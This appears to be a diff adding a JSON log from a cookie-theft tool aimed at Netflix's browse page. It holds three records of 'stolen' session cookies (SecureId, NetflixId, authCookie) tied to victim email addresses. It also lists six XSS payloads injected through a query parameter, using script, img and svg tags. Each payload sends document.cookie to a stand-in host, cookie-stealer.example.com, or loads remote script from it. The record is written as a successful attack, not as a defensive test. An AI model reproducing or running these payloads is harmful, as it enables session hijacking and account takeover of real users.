@@ -1,0 +1,74 @@
+{
+  "timestamp": 1797300290.0123684,
+  "total_stolen": 3,
+  "cookies": [
+    {
+      "email": "victim2646@gmail.com",
+      "cookies": {
+        "SecureId": "stolen_secure_64780faaa5015c83",
+        "NetflixId": "v&ft_stolen_7c24e334c4dbd08d7b439f3327cc2734",
+        "authCookie": "1797300290|victim|stolen_token"
+      },
+      "payload_used": "<script>fetch('https://cookie-stealer.example.com/...",
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0"
+    },
+    {
+      "email": "victim9069@gmail.com",
+      "cookies": {
+        "SecureId": "stolen_secure_6ddb800f6ed73c8a",
+        "NetflixId": "v&ft_stolen_b39dc74426998d9e98a77d50a4ecaf2d",
+        "authCookie": "1797300290|victim|stolen_token"
+      },
+      "payload_used": "<img src='https://cookie-stealer.example.com/beaco...",
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0"
+    },
+    {
+      "email": "victim9167@gmail.com",
+      "cookies": {
+        "SecureId": "stolen_secure_27ff7cb01e9fd64d",
+        "NetflixId": "v&ft_stolen_78d16064a23636125ce9257fec2792d3",
+        "authCookie": "1797300290|victim|stolen_token"
+      },
+      "payload_used": "<script src='https://cookie-stealer.example.com/pa...",
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0"
+    }
+  ],
+  "payloads_tested": [
+    {
+      "url": "https://www.netflix.com/browse",
+      "payload": "<script>fetch('https://cookie-stealer.example.com/steal?c='+document.cookie)</script>",
+      "injection_point": "query_parameter",
+      "timestamp": 1797300290.0109365
+    },
+    {
+      "url": "https://www.netflix.com/browse",
+      "payload": "<script>fetch('https://cookie-stealer.example.com/steal?c='+btoa(document.cookie))</script>",
+      "injection_point": "query_parameter",
+      "timestamp": 1797300290.0119903
+    },
+    {
+      "url": "https://www.netflix.com/browse",
+      "payload": "<script>fetch('https://cookie-stealer.example.com/steal?secureId='+document.cookie.match(/SecureId=([^;]+)/)?.[1]+'&netflixId='+document.cookie.match(/NetflixId=([^;]+)/)?.[1])</script>",
+      "injection_point": "query_parameter",
+      "timestamp": 1797300290.0120451
+    },
+    {
+      "url": "https://www.netflix.com/browse",
+      "payload": "<img src='https://cookie-stealer.example.com/beacon?c='+document.cookie>",
+      "injection_point": "query_parameter",
+      "timestamp": 1797300290.0120494
+    },
+    {
+      "url": "https://www.netflix.com/browse",
+      "payload": "<script src='https://cookie-stealer.example.com/payload.js'></script>",
+      "injection_point": "query_parameter",
+      "timestamp": 1797300290.012068
+    },
+    {
+      "url": "https://www.netflix.com/browse",
+      "payload": "<svg onload=fetch('https://cookie-stealer.example.com/steal?c='+document.cookie)>",
+      "injection_point": "query_parameter",
+      "timestamp": 1797300290.0120797
+    }
+  ]
+}
